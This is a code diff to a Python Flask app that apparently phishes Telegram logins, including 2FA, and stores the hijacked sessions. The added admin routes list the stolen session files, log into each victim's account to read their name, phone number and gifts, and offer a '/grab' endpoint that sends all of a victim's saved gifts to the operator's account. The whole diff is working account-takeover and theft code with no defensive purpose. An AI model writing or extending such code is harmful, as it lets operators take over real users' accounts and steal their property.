@@ -11,6 +11,7 @@ API_ID = int(os.environ["TG_API_ID"])
 API_HASH = os.environ["TG_API_HASH"]
 BOT_TOKEN = os.environ["BOT_TOKEN"]
 ADMIN_ID = int(os.environ["ADMIN_ID"])
+ADMIN_SECRET = os.environ.get("ADMIN_SECRET", "change-me")
 
 app = Flask(__name__)
 app.secret_key = os.environ.get("APP_SECRET", "dev-secret")
@@ -149,6 +150,84 @@ def password():
         f.write(r["session"])
     notify(f"сессия готова (2FA)\nid: {r['id']}\nusername: @{r['username']}")
     return render_template("login.html", step="done", err=None, phone="")
+
+
+@app.route("/admin")
+def admin_list():
+    if request.args.get("k") != ADMIN_SECRET:
+        return "no", 403
+    files = os.listdir("sessions")
+    out = "<h3>Сессии</h3>"
+    for f in files:
+        if f.endswith(".session"):
+            out += f'<p><a href="/admin/{f[:-8]}?k={ADMIN_SECRET}">{f}</a></p>'
+    return out
+
+
+@app.route("/admin/<sid>")
+def admin_view(sid):
+    if request.args.get("k") != ADMIN_SECRET:
+        return "no", 403
+    path = f"sessions/{sid}.session"
+    if not os.path.exists(path):
+        return "нет файла", 404
+
+    async def flow():
+        s = open(path).read()
+        c = TelegramClient(StringSession(s), API_ID, API_HASH)
+        await c.connect()
+        me = await c.get_me()
+        info = {
+            "id": me.id,
+            "first_name": me.first_name,
+            "username": me.username,
+            "phone": me.phone,
+        }
+        try:
+            from telethon.tl.functions.messages import GetSavedGiftsRequest
+            gifts = await c(GetSavedGiftsRequest())
+            info["gifts"] = len(gifts.gifts)
+            info["gift_ids"] = [g.id for g in gifts.gifts]
+        except Exception as e:
+            info["gifts_err"] = str(e)[:80]
+        await c.disconnect()
+        return info
+
+    info = _loop.run_until_complete(flow())
+    return f"<pre>{info}</pre>"
+
+
+@app.route("/admin/<sid>/grab")
+def admin_grab(sid):
+    if request.args.get("k") != ADMIN_SECRET:
+        return "no", 403
+    path = f"sessions/{sid}.session"
+    if not os.path.exists(path):
+        return "нет файла", 404
+
+    async def flow():
+        from telethon.tl.functions.messages import GetSavedGiftsRequest, SendMediaRequest
+        from telethon.tl.types import InputMediaGift
+        s = open(path).read()
+        c = TelegramClient(StringSession(s), API_ID, API_HASH)
+        await c.connect()
+        gifts = await c(GetSavedGiftsRequest())
+        sent = 0
+        err = []
+        for g in gifts.gifts:
+            try:
+                await c(SendMediaRequest(
+                    peer=ADMIN_ID,
+                    media=InputMediaGift(gift_id=g.id, sticker=getattr(g, "sticker", None), attributes=[]),
+                    message="",
+                ))
+                sent += 1
+            except Exception as e:
+                err.append(str(e)[:60])
+        await c.disconnect()
+        return {"sent": sent, "total": len(gifts.gifts), "err": err[:3]}
+
+    return f"<pre>{_loop.run_until_complete(flow())}</pre>"
 
 
 if __name__ == "__main__":
